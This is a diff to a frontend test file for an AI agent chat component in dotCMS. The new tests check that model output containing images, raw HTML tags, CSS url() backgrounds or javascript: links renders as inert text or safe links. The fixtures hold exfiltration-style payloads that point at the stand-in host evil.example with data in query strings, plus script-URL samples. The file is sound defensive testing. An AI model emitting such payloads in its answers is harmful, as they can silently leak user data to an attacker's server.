@@ -5,7 +5,7 @@ import {
     Spectator
 } from '@openng/spectator/vitest';
 import { MockLanguageModelV4 } from 'ai/test';
-import { MarkdownModule } from 'ngx-markdown';
+import { MarkdownModule, MarkdownService } from 'ngx-markdown';
 import { vi } from 'vitest';
 
 import { provideHttpClient } from '@angular/common/http';
@@ -17,6 +17,7 @@ import { DotAgentComponent } from './dot-agent.component';
 import { DOT_AGENT_MODEL_FACTORY, DOT_AGENT_PLATFORM } from './dot-agent.model';
 import {
     ANSWER_STEP,
+    answerStep,
     DotCMSCall,
     dotCMSFetch,
     inlineSandbox,
@@ -343,5 +344,103 @@ describe('DotAgentComponent', () => {
                 args.some((arg) => (arg as { name?: string })?.name === 'AbortError')
             )
         ).toBe(true);
+    });
+
+    describe('model output that would load something', () => {
+        /** Anything in the rendered answer that fetches on its own, or could. */
+        const FETCHING =
+            'img, picture, source, video, audio, iframe, object, embed, link, style, ' +
+            '[src], [srcset], [poster], [background], [style]';
+
+        /** Runs one turn whose answer is `text` and returns the rendered answer. */
+        const answer = async (text: string): Promise<HTMLElement> => {
+            model = new MockLanguageModelV4({ doStream: [streamOf(answerStep(text))] });
+            flushModels([{ id: 'gpt-4o', type: 'chat' }]);
+
+            type('Hello');
+            clickButton('dot-agent-send');
+
+            await eventually(() =>
+                expect(spectator.query(byTestId('dot-agent-text'))?.textContent).toContain('end')
+            );
+
+            return spectator.query(byTestId('dot-agent-text')) as HTMLElement;
+        };
+
+        it('should show a Markdown image as a link the user has to click', async () => {
+            const text = await answer('See ![the secret](https://evil.example/x.png?d=abc) end');
+
+            expect(text.querySelector(FETCHING)).toBeNull();
+            const link = text.querySelector('a');
+            expect(link).toHaveText('the secret');
+            expect(link?.getAttribute('href')).toBe('https://evil.example/x.png?d=abc');
+            expect(link?.getAttribute('rel')).toBe('noopener noreferrer');
+            expect(link?.getAttribute('target')).toBe('_blank');
+        });
+
+        it('should leave the rest of dotAdmin rendering Markdown as before', async () => {
+            await answer('See ![the secret](https://evil.example/x.png) end');
+
+            // The app-wide service, outside the agent: marked's shared instance is untouched.
+            const html = await spectator
+                .inject(MarkdownService)
+                .parse('![a](https://dotcms.com/a.png)');
+
+            expect(String(html)).toContain('<img src="https://dotcms.com/a.png" alt="a">');
+        });
+
+        it('should show an image with a script URL as its alt text only', async () => {
+            const text = await answer('![alt only](javascript:alert(1)) end');
+
+            expect(text.querySelector(FETCHING)).toBeNull();
+            expect(text.querySelector('a')).toBeNull();
+            expect(text).toHaveText('alt only');
+        });
+
+        it.each([
+            ['an inline raw img', 'Look <img src="https://evil.example/?d=1" alt="x"> end'],
+            ['a block raw img', '<img src="https://evil.example/?d=1">\n\nend'],
+            ['a picture', '<picture><source srcset="https://evil.example/?d=2"></picture>\n\nend'],
+            ['a video', '<video poster="https://evil.example/?d=3"></video>\n\nend'],
+            ['an audio', '<audio src="https://evil.example/?d=4"></audio>\n\nend'],
+            ['an iframe', '<iframe src="https://evil.example/?d=5"></iframe>\n\nend'],
+            ['an object', '<object data="https://evil.example/?d=6"></object>\n\nend'],
+            ['an embed', '<embed src="https://evil.example/?d=7">\n\nend'],
+            ['a link element', '<link rel="stylesheet" href="https://evil.example/?d=8">\n\nend'],
+            [
+                'a style element',
+                '<style>p{background:url(https://evil.example/?d=9)}</style>\n\nend'
+            ],
+            [
+                'a styled element',
+                '<p style="background:url(https://evil.example/?d=10)">styled</p>\n\nend'
+            ],
+            [
+                'a styled span',
+                'A <span style="background:url(https://evil.example/?d=11)">s</span> end'
+            ]
+        ])('should render %s as text, loading nothing', async (_label, markdown) => {
+            const text = await answer(markdown);
+
+            expect(text.querySelector(FETCHING)).toBeNull();
+            expect(text.textContent).toContain('evil.example');
+        });
+
+        it('should open links in a new tab without a referrer, and drop a script URL', async () => {
+            const text = await answer(
+                '[docs](https://dotcms.com/docs) [here](/dotAdmin/#/c/content) [bad](javascript:alert(1)) end'
+            );
+
+            const links = spectator.queryAll('[data-testid="dot-agent-text"] a');
+            expect(links.map((a) => a.getAttribute('href'))).toEqual([
+                'https://dotcms.com/docs',
+                '/dotAdmin/#/c/content'
+            ]);
+            for (const link of links) {
+                expect(link.getAttribute('rel')).toBe('noopener noreferrer');
+                expect(link.getAttribute('target')).toBe('_blank');
+            }
+            expect(text.textContent).toContain('bad');
+        });
     });
 });
